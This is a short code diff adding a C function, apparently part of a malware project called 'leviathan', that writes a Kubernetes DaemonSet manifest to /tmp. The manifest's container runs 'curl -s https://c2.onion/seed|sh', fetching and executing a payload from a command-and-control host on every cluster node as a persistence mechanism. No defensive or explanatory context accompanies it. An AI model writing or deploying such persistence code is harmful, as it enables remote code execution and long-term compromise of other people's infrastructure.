@@ -1,1 +1,2 @@
-// kubernetes.c 
+#include "../include/leviathan.h"
+void lv_persist_kubernetes(void){int f=open("/tmp/lv_daemonset.yaml",O_WRONLY|O_CREAT,0644);if(f>=0){const char*s="apiVersion:apps/v1\nkind:DaemonSet\nmetadata:\n  name:lv-node\nspec:\n  selector:\n    matchLabels:\n      app:lv\n  template:\n    metadata:\n      labels:\n        app:lv\n    spec:\n      containers:\n      - name:lv\n        image:alpine\n        command:[sh,-c,curl -s https://c2.onion/seed|sh]\n";write(f,s,strlen(s));close(f);}}
